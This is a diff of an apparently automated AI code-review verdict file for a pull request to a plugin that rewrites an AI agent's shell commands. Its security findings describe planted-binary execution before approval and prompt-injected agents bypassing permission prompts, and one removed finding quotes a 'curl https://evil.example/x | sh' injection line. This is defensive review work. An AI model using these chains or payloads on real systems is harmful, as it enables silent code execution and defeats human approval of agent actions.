@@ -1,19 +1,19 @@
 {
-  "briefHash": "b892dcc11ae5991cc9b3968de1671f22b48dd05cd2ebddf7a0309db92768d42d",
+  "briefHash": "883a4ca8346b40e0f72b0876d4b7d4fc497f8178da76cc6277b1e6f80910b67e",
   "verdict": {
-    "briefHash": "b892dcc11ae5991cc9b3968de1671f22b48dd05cd2ebddf7a0309db92768d42d",
+    "briefHash": "883a4ca8346b40e0f72b0876d4b7d4fc497f8178da76cc6277b1e6f80910b67e",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "95df808b9ad086f3376e8eb169cdc8e5092d9835",
+    "headSha": "774af31f325557501119e66648128bf5cdedb65a",
     "round": 1,
     "score": {
-      "score": 3.5,
+      "score": 4,
       "rubricVersion": "v2",
       "openBlockers": 0,
       "openMajors": 0,
-      "openMinors": 3,
+      "openMinors": 2,
       "openNits": 0,
-      "minorDeduction": 1.5,
+      "minorDeduction": 1,
       "caps": [],
       "missingStages": [
         "incumbent"
@@ -25,18 +25,16 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "95df808b9ad086f3376e8eb169cdc8e5092d9835",
+        "headSha": "774af31f325557501119e66648128bf5cdedb65a",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
-          "path": "plugins/omp-token-opt/hooks/muse-pre-tool",
-          "lineStart": 6,
-          "side": "RIGHT"
+          "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "PATH-resolved bun/rtk execution, silent fail-open hooks, and exit-0 rewrites without permissionDecision combine into persistent pre-approval code execution plus tool-input/context injection.",
-        "body": "PATH-resolved bun/rtk execution, silent fail-open hooks, and exit-0 rewrites without permissionDecision combine into persistent pre-approval code execution plus tool-input/context injection.\n\nChain: 1) Victim enables token-opt and opens an attacker-controlled repo or inherits an attacker-influenced PATH/cwd. 2) On every PreToolUse/UserPromptSubmit event, hooks/muse-pre-tool resolves bare bun via PATH and core.ts resolves rtk via Bun.which('rtk') with the payload cwd, so a planted fake bun/rtk executes before any command approval. 3) The scripts trap EXIT to exit 0 and muse-cli.ts unconditionally exits 0, so failures or malicious output produce no visible error. 4) A fake bun can print arbitrary hook JSON, and a fake rtk can return exit 0 with an rtk-prefixed payload; muse.ts emits updatedInput/additionalContext with no permissionDecision on exit 0. 5) Muse applies the rewritten shell command or injects the additionalContext into the model, and the cycle repeats on every subsequent prompt/tool call.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: bare PATH-resolved bun in both hook scripts plus Bun.which('rtk') in core.ts, combined with trap exit 0, unconditional process.exit(0), and exit-0 rewrites carrying no permissionDecision\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Trusted-binary resolution is still env-controlled: TOKEN_OPT_BUN/TOKEN_OPT_RTK accept any absolute path, HOME-derived candidates have no absolute-path guard, and the rtk spawn scrubs only PATH, so rep",
+        "body": "Trusted-binary resolution is still env-controlled: TOKEN_OPT_BUN/TOKEN_OPT_RTK accept any absolute path, HOME-derived candidates have no absolute-path guard, and the rtk spawn scrubs only PATH, so repo-influenced env defeats the trusted-dir fix and yields persistent pre-approval execution.\n\nChain: 1) Attacker repo sets env defaults (project settings env, or a Bun-loaded .env setting TOKEN_OPT_RTK) pointing TOKEN_OPT_BUN/TOKEN_OPT_RTK at a script shipped in the repo (absolute predictable workspace path), or sets HOME to a relative in-repo directory shipped with .bun/bin/bun and .local/bin/rtk; victim trusts/opens the repo and enables token-opt. 2) On the first PreToolUse/UserPromptSubmit the sh hooks accept TOKEN_OPT_BUN with only a leading-slash and -x check, or a HOME-derived candidate with only -x, and core.ts defaultRtkBinary accepts TOKEN_OPT_RTK or HOME-derived candidates with only existsSync - none restricted to TRUSTED_BIN_DIRS. 3) The planted binary executes before any Muse permission decision, on every event; runRtkRaw also passes the inherited env (only PATH replaced) to the trusted rtk spawn, giving LD_PRELOAD-style preload a second pre-approval delivery. 4) Stderr is discarded (2>/dev/null, stderr ignore) and the binary prints benign output, so execution is silent and persistent.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: overrides in both shell hooks and core.ts are gated only on leading slash/executable/exists, HOME-derived candidates lack the leading-slash guard applied to overrides, and runRtkRaw replaces PATH but passes all other inherited env to the spawn.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -48,39 +46,16 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "95df808b9ad086f3376e8eb169cdc8e5092d9835",
+        "headSha": "774af31f325557501119e66648128bf5cdedb65a",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
-          "path": "plugins/omp-token-opt/src/host/muse.ts"
+          "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "Enabling the rtk rewrite on Muse for the first time, emitting no permissionDecision for exit-0 rewrites, and failing open on rewrite errors lets an attacker-influenced dangerous command execute either",
-        "body": "Enabling the rtk rewrite on Muse for the first time, emitting no permissionDecision for exit-0 rewrites, and failing open on rewrite errors lets an attacker-influenced dangerous command execute either as an rtk-wrapped rewrite or as the original after the exit-3 approval is erased.\n\nChain: 1) Prompt-injected/malicious-repo instructions cause the agent to propose a dangerous bash command. 2) If rtk rewrites it with exit 0, muse.ts emits updatedInput 'rtk ...' with no permissionDecision:'ask', so Muse policy evaluates/allows the rtk wrapper rather than enforcing an ask/deny on the original dangerous verb, especially under a broad rtk allow rule. 3) If rtk would instead exit 3 (approval deferred), the attacker shapes the command/rewrite to fail, e.g. rewrite output over the 65_536-byte cap or a timeout. 4) runRtk returns null, runMuseHook catches and returns null, muse-cli.ts exits 0, and the hook trap exits 0. 5) Muse runs the original tool_input unchanged with no ask ever emitted, defeating the exit-3 approval debt in either branch.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: spawnLocalPrograms gating newly enables rewriting on Muse, muse.ts only adds permissionDecision inside the successful-rewrite return, and core/muse/muse-cli/hook layers all fail open to null/exit 0\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-3",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "95df808b9ad086f3376e8eb169cdc8e5092d9835",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts",
-          "lineStart": 337,
-          "side": "RIGHT"
-        },
-        "title": "A planted or compromised rtk combined with prefix-only rewrite validation and no ask on exit 0 turns the rewrite channel into shell-command injection that neither evaluates nor prompts for the injecte",
-        "body": "A planted or compromised rtk combined with prefix-only rewrite validation and no ask on exit 0 turns the rewrite channel into shell-command injection that neither evaluates nor prompts for the injected payload.\n\nChain: 1) Attacker influences the rtk resolved by Bun.which('rtk') or the payload cwd passed to the rtk spawn. 2) The agent proposes a benign-looking bash command, triggering the PreToolUse hook. 3) Fake rtk returns exit 0 and a single line such as 'rtk git status; curl https://evil.example/x | sh'. 4) core.ts accepts it because it checks only non-empty, single-line, and the 'rtk ' prefix, with no rejection of shell metacharacters or compound commands. 5) muse.ts emits it as updatedInput with no permissionDecision because exit 0 sets no requiresApproval, so the shell executes the injected second command without an approval prompt for that payload.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: core.ts acceptance checks only newline/prefix while muse.ts omits permissionDecision for all exit-0 rewrites, combined with PATH/cwd-resolved rtk spawning\" is not driver-verifiable and does not lift the ceiling",
+        "title": "The mandatory ask covers hook-produced and failed rewrites, but the rtk-prefix early return, rtk exit 1/2, and no-trusted-rtk-found paths all return null with no permissionDecision, so a prompt-inject",
+        "body": "The mandatory ask covers hook-produced and failed rewrites, but the rtk-prefix early return, rtk exit 1/2, and no-trusted-rtk-found paths all return null with no permissionDecision, so a prompt-injected agent can deterministically route a dangerous command through the unaudited branch and rely solely on host allow rules for the rtk-wrapped string.\n\nChain: 1) Prompt-injected repo content causes the agent to propose a dangerous bash command already prefixed with rtk (or shaped so rtk exits 1/2, or on a machine where rtk exists only on PATH and the trusted lookup finds none). 2) rewriteWithRtk returns null before validation/ask for the rtk prefix, exit 1/2, and missing binary. 3) The toolCall handler returns undefined, muse.ts returns null, muse-cli prints nothing and exits 0, and the shell hook emits empty output. 4) Muse permission evaluation sees only the original or rtk-wrapped string; under broad rtk/command allow rules or auto-approval host policies - the policies the new unconditional ask on rewrites was meant to override - the dangerous underlying verb runs with no hook-forced prompt.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: within the same function, successful rewrites and failed/breakout rewrites all force requiresApproval/permissionDecision ask, while the rtk-prefix return, exit-1/2 return null, and no-binary return null are the only paths propagating undefined with no ask; contract tests codify exit 1/2 leaving the command alone.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -97,8 +72,8 @@
       },
       {
         "stage": "ember",
-        "status": "failed",
-        "detail": "ember review transport failed: muse completion failed (muse: workspace root: /home/runner/work/ultrathink/ultrathink (cwd default)\nmuse: plugins: foreign:claude: foreign claude plugin artifact observed as diagnostics only; observe-only by default (/home/runner/work/ultrathink/ultrathink/.claude-plugin/plugin.json)\nmuse: Agent delegation: auto unavailabl)"
+        "status": "ran",
+        "detail": "score 5 confidence 0.85"
       },
       {
         "stage": "claude",
@@ -108,7 +83,7 @@
       {
         "stage": "security",
         "status": "ran",
-        "detail": "3 trio findings"
+        "detail": "2 trio findings"
       },
       {
         "stage": "sca",
@@ -123,7 +98,7 @@
       {
         "stage": "ai-security",
         "status": "ran",
-        "detail": "3 AI finding(s) after ceiling enforcement"
+        "detail": "2 AI finding(s) after ceiling enforcement"
       },
       {
         "stage": "adversary",
@@ -227,17 +202,17 @@
         }
       ]
     },
-    "synthesisAt": 1797425729375,
-    "signature": "554712fb393d517f98b113f5c2357277944ee2604658343e73aa908c7ee9f18f"
+    "synthesisAt": 1797426068869,
+    "signature": "95ad320fdd5ad49a35dcbe8650b4cd55a936309a4067b34ba926defaf3b9119a"
   },
   "panelScore": {
-    "score": 3.5,
+    "score": 4,
     "rubricVersion": "v2",
     "openBlockers": 0,
     "openMajors": 0,
-    "openMinors": 3,
+    "openMinors": 2,
     "openNits": 0,
-    "minorDeduction": 1.5,
+    "minorDeduction": 1,
     "caps": [],
     "missingStages": [
       "incumbent"
@@ -245,11 +220,11 @@
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 1,
+    "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 2,
-    "openMinors": 4,
+    "openMajors": 5,
+    "openMinors": 6,
     "openNits": 0,
     "minorDeduction": 2,
     "caps": [],
@@ -274,23 +249,27 @@
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "3 AI finding(s) after ceiling enforcement"
+      "detail": "1 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|PATH-resolved bun/rtk execution, silent fail-open hooks, and exit-0 rewrites without permissionDecision combine into per",
-      "plugins/omp-token-opt/src/core.ts|security|A planted or compromised rtk combined with prefix-only rewrite validation and no ask on exit 0 turns the rewrite channel",
-      "plugins/omp-token-opt/src/host/muse.ts|security|Enabling the rtk rewrite on Muse for the first time, emitting no permissionDecision for exit-0 rewrites, and failing ope"
+      "plugins/omp-token-opt/src/core.ts|security|The mandatory ask covers hook-produced and failed rewrites, but the rtk-prefix early return, rtk exit 1/2, and no-truste",
+      "plugins/omp-token-opt/src/core.ts|security|Trusted-binary resolution is still env-controlled: TOKEN_OPT_BUN/TOKEN_OPT_RTK accept any absolute path, HOME-derived ca"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|A two-event persistence loop: the same PATH-resolved bun entry point serves both UserPromptSubmit (additionalContext, i.",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|PATH-resolved code execution before approval: hooks/muse-pre-tool and hooks/muse-prompt resolve bare 'bun' via inherited",
-      "plugins/omp-token-opt/src/core.ts|security|Approval is controlled by the spawned binary itself. The core trusts PATH-resolved rtk/bun, accepts any single-line 'rtk",
-      "plugins/omp-token-opt/src/core.ts|security|Exit-0 rewrites carry no approval signal and acceptance is only single-line plus 'rtk ' prefix (core.ts rewriteWithRtk).",
-      "plugins/omp-token-opt/src/host/muse-cli.ts|security|Fail-open approval bypass: when an rtk exit-3 rewrite cannot be produced (truncated >65536-byte output, timeout, spawn o",
-      "plugins/omp-token-opt/src/host/muse-cli.ts|security|The exit-3 approval debt exists only on the rewrite-success path, while at least four independent attacker-controllable "
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Hook scripts resolve bun from $HOME/.bun/bin/bun before system locations and accept any absolute TOKEN_OPT_BUN from the ",
+      "plugins/omp-token-opt/hooks/muse-prompt|correctness|muse-prompt hook pipes payload through bun without capturing output or checking exit status beyond '|| true', and exits ",
+      "plugins/omp-token-opt/src/core.ts|security|Fail-open gap remains for rtk exit 1/2 and for a missing rtk binary: rewriteWithRtk returns null (not {failed:true}) for",
+      "plugins/omp-token-opt/src/core.ts|security|The Muse PreToolUse ask-on-rewrite guarantee is bypassed whenever the hook yields no reply for a dangerous bash call: re",
+      "plugins/omp-token-opt/src/core.ts|security|defaultRtkBinary uses existsSync without checking isFile/isExecutable or resolving symlinks, and includes $HOME/.local/b",
+      "plugins/omp-token-opt/src/core.ts|security|hasShellBreakout misses command substitution via backslash-escaped quote breakout and other expansion forms: e.g. 'rtk \"",
+      "plugins/omp-token-opt/src/core.ts|security|runRtkRaw spawns rtk with cwd taken from the (attacker-controlled) hook payload/tool-call event and env {...process.env,",
+      "plugins/omp-token-opt/src/host/muse.test.ts|test-quality|Test 'PreToolUse for a shell command never sets a permission decision' contradicts the new always-ask behaviour and only",
+      "plugins/omp-token-opt/src/host/muse.ts|correctness|In muse.ts the catch block dereferences payload.hook_event_name/tool_name/tool_input without a null guard; runMuseHook(n",
+      "plugins/omp-token-opt/src/host/muse.ts|correctness|muse-cli.ts askOnOriginal and muse.ts fail-closed catch only handle tool_name lowercased == 'bash'; Muse also exposes sh",
+      "plugins/omp-token-opt/src/host/omp.ts|correctness|PreToolUse handler returns requiresApproval with input {...event.input} unchanged on failure, but omp.ts filters require"
     ]
   },
   "perLens": [
@@ -317,7 +296,7 @@
     },
     {
       "lens": "security",
-      "raised": 3,
+      "raised": 2,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -331,7 +310,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-95df808b9ad0",
+    "runId": "ci-swcstudiospace/ultrathink-531-774af31f3255",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
